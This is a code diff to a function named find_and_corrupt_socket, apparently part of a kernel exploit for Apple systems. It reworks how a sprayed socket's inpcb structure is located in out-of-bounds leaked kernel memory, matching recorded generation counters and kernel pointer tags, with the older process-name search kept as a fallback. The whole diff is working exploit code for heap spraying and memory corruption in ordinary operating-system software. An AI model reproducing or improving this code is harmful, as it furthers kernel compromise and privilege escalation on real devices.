@@ -483,18 +483,42 @@ int find_and_corrupt_socket(mach_port_t memoryObject, mach_vm_offset_t seekingOf
 	int searchStartIdx = 0;
 	bool targetFound = false;
 	uint64_t pcbStartOffset = 0;
-	void *found = NULL;
-	do {
-		found = memmem(readBuffer + searchStartIdx, OOB_SIZE - searchStartIdx, executableName, strlen(executableName));
-		if (found) {
-			pcbStartOffset = (uint64_t)found - (uint64_t)readBuffer & 0xFFFFFFFFFFFFFC00;
-			if (*(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8)) {
-				targetFound = true;
-				break;
-			}
+
+	// Primary identification: every sprayed socket got an inp_gencnt from
+	// syscall(336) and we recorded all of them. The inpcb keeps that value at
+	// +0x78, so a qword inside [firstPcbId, lastPcbId] pins the struct base
+	// without relying on the process-name string (which matches text pages and
+	// produced the 0x6c202c6f6e3a6e69 false positive).
+	uint64_t firstPcbId = socketPcbIds.firstObject.unsignedLongLongValue;
+	uint64_t lastPcbId = socketPcbIds.lastObject.unsignedLongLongValue;
+	for (uint64_t off = 0; off + 0x200 <= OOB_SIZE; off += 8) {
+		uint64_t gencnt = *(uint64_t *)((uintptr_t)readBuffer + off + 0x78);
+		if (gencnt < firstPcbId || gencnt > lastPcbId) {
+			continue;
 		}
-		searchStartIdx += 0x400;
-	} while (found == NULL && searchStartIdx < OOB_SIZE);
+		uint64_t sockPtr = *(uint64_t *)((uintptr_t)readBuffer + off + OFFSET_PCB_SOCKET);
+		if ((sockPtr & 0xFFFF000000000000ULL) != 0xFFFF000000000000ULL) {
+			continue;
+		}
+		pcbStartOffset = off;
+		targetFound = true;
+		break;
+	}
+
+	if (!targetFound) {
+		void *found = NULL;
+		do {
+			found = memmem(readBuffer + searchStartIdx, OOB_SIZE - searchStartIdx, executableName, strlen(executableName));
+			if (found) {
+				pcbStartOffset = (uint64_t)found - (uint64_t)readBuffer & 0xFFFFFFFFFFFFFC00;
+				if (*(uint64_t *)((uintptr_t)readBuffer + pcbStartOffset + OFFSET_ICMP6FILT + 8)) {
+					targetFound = true;
+					break;
+				}
+			}
+			searchStartIdx += 0x400;
+		} while (found == NULL && searchStartIdx < OOB_SIZE);
+	}
 
 	if (targetFound) {
 		printf("[+] pcbStartOffset: %#llx\n", pcbStartOffset);
